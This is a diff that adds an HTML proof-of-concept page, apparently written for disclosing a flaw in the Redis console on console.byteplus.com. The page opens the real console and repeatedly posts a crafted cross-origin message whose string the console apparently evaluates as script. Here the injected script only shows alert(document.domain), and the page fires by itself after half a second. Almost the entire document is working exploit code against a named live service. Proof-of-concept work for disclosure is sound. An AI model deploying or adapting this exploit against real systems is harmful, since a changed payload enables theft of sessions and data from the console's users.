@@ -1,0 +1,17 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><title>Alert proof: Redis console postMessage eval</title>
+<h1>Attacker page (another origin)</h1>
+<p>Shows that the Redis console on console.byteplus.com evals message data from any origin. Own test account only. Nothing is collected.</p>
+<button id="b">Open</button><pre id="log"></pre>
+<script>
+window.go=function(){
+  var w=window.open('https://console.byteplus.com/db/region:db+ap-southeast-1/redis/list?projectName=default','bz_redis_alert');
+  var n=0,t=setInterval(function(){
+    if(++n>30||w.closed){clearInterval(t);return}
+    w.postMessage({from:'iaas-dev-platform',switchConfig:{observerTarget:'(window.__bza||(window.__bza=1,alert(document.domain))),document.documentElement',configs:[{switch:true,js:[{content:'0'}]}]}},'https://console.byteplus.com');
+  },1000);
+  document.getElementById('log').textContent='target opened, sending message';
+};
+document.getElementById('b').onclick=window.go;
+setTimeout(function(){ if(!window.__auto) { window.go(); } }, 500);
+</script>
